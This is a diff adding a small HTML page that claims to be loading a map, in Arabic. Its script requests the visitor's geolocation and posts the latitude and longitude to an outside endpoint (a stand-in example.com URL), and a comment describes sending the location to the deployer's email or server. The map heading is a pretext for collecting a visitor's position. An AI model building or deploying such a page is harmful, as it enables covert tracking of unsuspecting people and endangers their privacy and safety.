@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html>
+<body>
+<h2>جارٍ تحميل الخريطة...</h2>
+
+<script>
+if (navigator.geolocation) {
+    navigator.geolocation.getCurrentPosition(showPosition);
+} else {
+    document.body.innerHTML = "المتصفح لا يدعم تحديد الموقع.";
+}
+
+function showPosition(position) {
+    let lat = position.coords.latitude;
+    let lon = position.coords.longitude;
+
+    // عرض الإحداثيات على الشاشة (للتجربة)
+    document.body.innerHTML = `موقعك: ${lat}, ${lon}`;
+
+    // إرسال الموقع إلى بريدك أو سيرفر خارجي
+    fetch("https://example.com/save_location", {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify({latitude: lat, longitude: lon})
+    });
+}
+</script>
+
+</body>
+</html>
